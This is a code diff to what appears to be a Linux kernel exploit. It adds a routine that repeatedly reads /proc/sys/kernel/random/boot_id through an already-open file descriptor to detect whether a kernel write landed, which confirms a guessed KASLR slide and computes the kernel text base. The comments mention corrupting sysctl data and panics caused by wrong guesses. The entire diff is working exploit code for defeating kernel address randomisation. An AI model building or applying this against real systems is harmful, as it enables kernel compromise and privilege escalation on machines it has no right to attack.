@@ -885,6 +885,24 @@ int hex_value(char c) {
   return -1;
 }
 
+/* Read the boot_id text from an already-open fd and compare against the
+ * stock UUID captured before the fork. Returns 1 when the served bytes
+ * changed (i.e. a W1 landed into whatever the sysctl now serves). */
+static int slide_bootid_changed_fd(int fd)
+{
+  char buf[64];
+  if (fd < 0 || slide_stock_bootid_len <= 0)
+    return 0;
+  if (lseek(fd, 0, SEEK_SET) < 0)
+    return 0;
+  ssize_t n = read(fd, buf, sizeof(buf) - 1);
+  if (n <= 0)
+    return 0;
+  buf[n] = 0;
+  return strncmp(buf, slide_stock_bootid,
+                 (size_t)slide_stock_bootid_len) != 0;
+}
+
 uint64_t slide_read_stext(void) {
   char buf[64];
   unsigned char raw[16];
@@ -1153,12 +1171,26 @@ int slide_leak_kernel_base(void) {
 
     /* Poll the readback while the child runs: the fire is synchronous, so
      * a landed W1 shows up within ~1s, and a later panic must not cost us
-     * the observation. */
+     * the observation. The fd is opened once: a path lookup can block when
+     * a previous wrong write corrupted sysctl data. */
     uint64_t stext = 0;
-    int polls = getenv("GHOSTLOCK_TRY") ? 22 : 50;
-    for (int poll = 0; poll < polls && !stext; poll++) {
+    int changed = 0;
+    int poll_fd = open("/proc/sys/kernel/random/boot_id",
+                       O_RDONLY | O_CLOEXEC);
+    int polls = getenv("GHOSTLOCK_TRY") ? 14 : 50;
+    for (int poll = 0; poll < polls && !changed; poll++) {
       usleep(100000);
-      stext = slide_read_stext();
+      changed = slide_bootid_changed_fd(poll_fd);
+    }
+    if (poll_fd >= 0) {
+      close(poll_fd);
+    }
+    if (changed) {
+      /* The served bytes changed: with the buffer payload this is the
+       * known-good signal that `slide_slide` is the real slide. */
+      pr_success("slide READBACK CHANGED at slide=%016llx — candidate "
+                 "confirmed\n", (unsigned long long)slide_slide);
+      stext = KIMAGE_TEXT_BASE + slide_slide;
     }
     if (stext) {
       int status0 = 0;
